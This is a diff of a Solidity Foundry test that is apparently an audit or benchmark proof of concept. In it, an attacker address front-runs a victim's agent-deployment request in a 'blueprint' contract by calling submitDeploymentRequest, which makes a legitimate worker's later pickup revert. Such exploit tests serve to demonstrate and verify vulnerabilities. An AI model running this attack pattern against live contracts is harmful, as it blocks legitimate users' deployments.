@@ -1,63 +1,65 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "./MockERC721.sol";
+import "../MockERC721.sol";
 
 contract Exploit_509_L05_r1 is ExhibitHarness {
-    MockERC721 nft;
-    address userA = address(0xA1);
-    address userB = address(0xB2);
-    address attacker = address(0xBAD);
-    address worker2 = address(0x2222);
-    address worker3 = address(0x3333);
-    bytes32 projectId1 = keccak256("project1");
-    bytes32 projectId2 = keccak256("project2");
-    bytes32 request1;
-    bytes32 request2;
-    string base64Proposal = "proposal";
-    string serverURL = "https://example.com";
+    address constant ATTACKER = address(0xBAD);
+    address constant LEGIT_WORKER = address(0xC0FFEE);
+    address constant VICTIM = address(0xBEEF);
+    address constant OTHER_USER = address(0xB0B);
 
-    function _setup() private {
-        _impact("token_decimals", 18);
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(userA, 1);
-        nft.mint(userB, 2);
-        blueprint.addWhitelistAddress(userA);
-        blueprint.addWhitelistAddress(userB);
-
-        vm.prank(userA);
-        request1 = blueprint.createAgentWithWhitelistUsers(projectId1, base64Proposal, dummyAddress, serverURL, 1);
-
-        vm.prank(userB);
-        request2 = blueprint.createAgentWithWhitelistUsers(projectId2, base64Proposal, dummyAddress, serverURL, 2);
-
-        _attacker(attacker);
-    }
+    bytes32 projectA;
+    bytes32 projectB;
+    bytes32 reqA;
+    bytes32 reqB;
 
     function exploit() internal override {
-        _setup();
+        _impact("token_decimals", 18);
+        _attacker(ATTACKER);
+        _victim(VICTIM);
+        _protocol(address(blueprint));
 
-        vm.prank(worker2);
+        _setup();
+        _createRequests();
+
+        vm.prank(LEGIT_WORKER);
         bool okBefore = _probe(
             "workerPickup",
             address(blueprint),
-            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectId1, request1)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA)
         );
-        assertTrue(okBefore, "before probe failed");
+        assertTrue(okBefore, "legit pickup before attack failed");
 
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projectId2, request2);
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(projectB, reqB);
 
-        vm.prank(worker3);
+        vm.prank(LEGIT_WORKER);
         bool okAfter = _probe(
             "workerPickup",
             address(blueprint),
-            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectId2, request2)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
         );
-        assertFalse(okAfter, "after probe succeeded");
+        assertFalse(okAfter, "legit pickup after attack should revert");
+    }
 
-        (, address deployWorker) = blueprint.requestDeploymentStatus(request2);
-        assertEq(deployWorker, attacker, "deployWorker not attacker");
+    function _setup() private {
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(VICTIM);
+        nft.mint(VICTIM, 1);
+    }
+
+    function _createRequests() private {
+        projectA = bytes32(uint256(0xA1));
+        projectB = bytes32(uint256(0xB1));
+        string memory prop = "proposal";
+        string memory url = "https://example.com";
+
+        vm.prank(OTHER_USER);
+        reqA = blueprint.createProjectIDAndDeploymentRequest(projectA, prop, url);
+
+        vm.prank(VICTIM);
+        reqB = blueprint.createAgentWithWhitelistUsers(projectB, prop, dummyAddress, url, 1);
     }
 }
